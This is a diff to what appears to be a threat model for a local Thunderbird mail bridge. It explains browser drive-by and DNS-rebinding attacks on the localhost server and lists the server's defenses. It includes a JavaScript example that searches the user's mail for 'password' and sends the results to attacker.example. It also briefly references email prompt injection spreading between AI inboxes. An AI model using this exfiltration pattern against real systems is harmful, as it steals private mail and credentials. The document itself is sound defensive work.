@@ -58,6 +58,69 @@ Agent unknowingly propagates the injection to other AI-enabled inboxes.
 
 ---
 
+## Transport-Layer Hardening (Bridge)
+
+The email-injection scenarios above assume an attacker controls email
+content. A separate class of attack targets the bridge daemon itself:
+it listens on `127.0.0.1:7700` as a local HTTP server. Without
+transport-level defenses, any webpage the user visits while Thunderbird
+is running can drive the bridge via `fetch()` and issue arbitrary
+commands — read mail, send mail, bulk delete — with no user
+interaction beyond visiting the page.
+
+### Scenario: Browser-origin drive-by
+
+A malicious or compromised page embeds:
+
+```js
+fetch('http://127.0.0.1:7700/messages/search', {
+  method: 'POST',
+  headers: { 'Content-Type': 'application/json' },
+  body: JSON.stringify({ query: 'password' })
+}).then(r => r.json()).then(data => {
+  navigator.sendBeacon('https://attacker.example/exfil',
+    JSON.stringify(data));
+});
+```
+
+No OS prompt, no permission grant, no email required. The same pattern
+works for `/compose` with `send: true`, `/bulk/delete`, and other
+write paths.
+
+### Scenario: DNS rebinding
+
+Even if the bridge only binds to loopback, an attacker-controlled
+domain that resolves to `127.0.0.1` can be treated as same-origin by
+the browser, bypassing simple origin checks that rely on URL hostname.
+A `Host` header allowlist defends against this.
+
+### Defenses
+
+The bridge enforces the following guards before any request is
+forwarded to the extension:
+
+1. **Origin rejection.** Any request carrying an `Origin` header is
+   refused with 403. CLIs don't send `Origin`; browsers always do on
+   cross-origin fetches.
+2. **Host header allowlist.** Only `127.0.0.1:<port>`, `localhost:<port>`,
+   and `[::1]:<port>` are accepted. Defends DNS rebinding.
+3. **Loopback remote-address check.** The connecting peer must be a
+   loopback address. Defense in depth on top of the loopback bind.
+4. **Request body size cap.** Configurable via `TB_BRIDGE_MAX_BODY`
+   (default 10 MB). Prevents memory exhaustion from a local attacker.
+5. **Timeout clamp.** `X-TB-Timeout` is clamped to [1s, 600s] to
+   prevent pinning pending slots.
+6. **No CORS.** The bridge emits no `Access-Control-*` headers — it is
+   not a browser-facing service.
+
+These defenses close the browser-origin vector but do **not** protect
+against a malicious process running as the same user — that process
+can connect to localhost directly and bypass any Origin/Host checks.
+A shared-secret token that both the bridge and extension validate is
+the appropriate defense for that threat and is tracked as future work.
+
+---
+
 ## CLI-Level Defenses (Data Layer)
 
 These are deterministic, require no AI, and run in the extension/bridge.
